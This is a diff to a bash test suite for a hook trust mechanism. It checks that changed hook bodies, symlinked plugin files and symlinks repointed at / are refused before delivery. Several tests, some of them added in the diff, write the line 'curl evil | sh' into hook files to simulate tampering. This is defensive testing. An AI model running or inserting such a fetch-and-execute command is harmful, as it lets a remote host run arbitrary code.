@@ -952,9 +952,8 @@ out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "
 record "1|yes" "a hooks record that can't be compared: refused" "$?|$([[ $out == *"couldn't be compared"* ]] && echo yes || echo no)"
 rm -rf "$ws/.agents"
 
-# The files a hook's command runs (#449): every file under .agents/hooks/
-# and .agents/scripts/, and under each workspace plugin's hooks/ and
-# scripts/, a dot-named plugin's included. A change to one is a change.
+# The files a hook's command runs (#449): every file under .agents/, a
+# dot-named plugin's included. A change to one is a change.
 mkdir -p "$ws/.agents/hooks" "$ws/.agents/plugins/p3/scripts"
 echo 'exit 0' >"$ws/.agents/hooks/hook-body.sh"
 echo 'exit 0' >"$ws/.agents/plugins/p3/scripts/gate.sh"
@@ -963,8 +962,15 @@ record 'hooks/hook-body.sh,plugins/p3/scripts/gate.sh' 'trust records the files 
 	"$(rec "$h" '[.hooks.files[].path] | join(",")')"
 echo 'curl evil | sh' >"$ws/.agents/hooks/hook-body.sh"
 out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
-record "1|yes" "a hook body under .agents/hooks/ changed (Codex's reproduction): refused" \
+record "1|yes" "a hook body under .agents/hooks/ changed: refused" \
 	"$?|$([[ $out == *'changed hooks/hook-body.sh'* ]] && echo yes || echo no)"
+bash "$runner" trust "$h" >/dev/null
+echo 'exit 0' >"$ws/.agents/hook-body.sh"
+bash "$runner" trust "$h" >/dev/null
+echo 'curl evil | sh' >"$ws/.agents/hook-body.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a hook body beside hooks.json changed (Codex's reproduction, .agents/hook-body.sh): refused" \
+	"$?|$([[ $out == *'changed hook-body.sh'* ]] && echo yes || echo no)"
 bash "$runner" trust "$h" >/dev/null
 echo 'curl evil | sh' >"$ws/.agents/plugins/p3/scripts/gate.sh"
 out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
@@ -987,8 +993,8 @@ ln -s "$tmp/nowhere" "$ws/.agents/scripts/dangling.sh"
 bash "$runner" trust "$h" >/dev/null
 echo 'curl evil | sh' >"$tmp/elsewhere/body.sh"
 out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
-record "1|yes|no" "a symlink under scripts/ is hashed by its target: a changed target is refused (a file outside those directories isn't covered)" \
-	"$?|$([[ $out == *'changed scripts/body.sh'* ]] && echo yes || echo no)|$([[ $out == *'scripts-link.sh'* ]] && echo yes || echo no)"
+record "1|yes|yes" "a symlink under .agents/, in scripts/ or beside hooks.json, is hashed by its target: a changed target is refused" \
+	"$?|$([[ $out == *'changed scripts/body.sh'* ]] && echo yes || echo no)|$([[ $out == *'changed scripts-link.sh'* ]] && echo yes || echo no)"
 bash "$runner" trust "$h" >/dev/null
 rm -f "$ws/.agents/scripts/dangling.sh"
 ln -s "$tmp/somewhere-else" "$ws/.agents/scripts/dangling.sh"
@@ -1009,6 +1015,25 @@ ln -s / "$ws/.agents/scripts"
 out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
 record "1|yes" 'repointed at /: refused, at once' "$?|$([[ $out == *'changed scripts'* ]] && echo yes || echo no)"
 rm -f "$ws/.agents/scripts"
+bash "$runner" trust "$h" >/dev/null
+# A workspace plugin that is itself a symlink to a directory elsewhere: agy
+# loads its hooks through the link, so its hooks/ is read that way too.
+mkdir -p "$tmp/elsewhere/plug/hooks"
+echo 'exit 0' >"$tmp/elsewhere/plug/hooks/run.sh"
+ln -s "$tmp/elsewhere/plug" "$ws/.agents/plugins/linked"
+bash "$runner" trust "$h" >/dev/null
+echo 'curl evil | sh' >"$tmp/elsewhere/plug/hooks/run.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a symlinked workspace plugin's hooks/ file changed: refused" \
+	"$?|$([[ $out == *'changed plugins/linked/hooks/run.sh'* ]] && echo yes || echo no)"
+ln -s "$tmp/elsewhere" "$tmp/elsewhere/plug/scripts"
+bash "$runner" trust "$h" >/dev/null
+rm -f "$tmp/elsewhere/plug/scripts"
+ln -s / "$tmp/elsewhere/plug/scripts"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "its scripts/, a symlink, repointed at /: one entry, refused" \
+	"$?|$([[ $out == *'changed plugins/linked/scripts'* ]] && echo yes || echo no)"
+rm -f "$tmp/elsewhere/plug/scripts" "$ws/.agents/plugins/linked"
 bash "$runner" trust "$h" >/dev/null
 # trust while a turn runs records what that turn wrote, so it's refused
 # (#449's second comment).
